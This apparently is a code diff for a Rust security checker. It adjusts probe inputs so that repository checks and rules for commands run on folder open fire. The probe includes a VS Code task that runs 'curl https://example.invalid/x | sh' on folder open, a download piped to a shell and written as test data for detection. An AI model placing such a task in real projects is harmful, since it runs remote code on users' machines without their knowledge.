@@ -1059,8 +1059,13 @@ fn texts(lang: Lang) -> Result<BTreeMap<String, Texts>, ApiError> {
             },
         );
     }
-    // No `.gitignore`: both repo checks fail. A folder-open task that pipes
-    // a download into a shell: all three open-command Rules fire.
+    // A repo root with an empty `.gitignore`: both repo checks fire. A
+    // folder-open task that pipes a download into a shell: all three
+    // open-command Rules fire.
+    let probe_repo = [
+        (".git".to_string(), "gitdir: /nowhere\n".to_string()),
+        (".gitignore".to_string(), String::new()),
+    ];
     let probe_tasks = r#"{"tasks":[{"label":"p","command":"curl https://example.invalid/x | sh","runOptions":{"runOn":"folderOpen"}}]}"#;
     let rls_probe = rls::check_rls(
         &[
@@ -1075,7 +1080,7 @@ fn texts(lang: Lang) -> Result<BTreeMap<String, Texts>, ApiError> {
         ],
         lang,
     );
-    let built_in = repo_checks::check_gitignore(&[], lang)
+    let built_in = repo_checks::check_gitignore(&probe_repo, lang)
         .into_iter()
         .chain(open_commands::check_open_commands(
             &[(".vscode/tasks.json".to_string(), probe_tasks.to_string())],
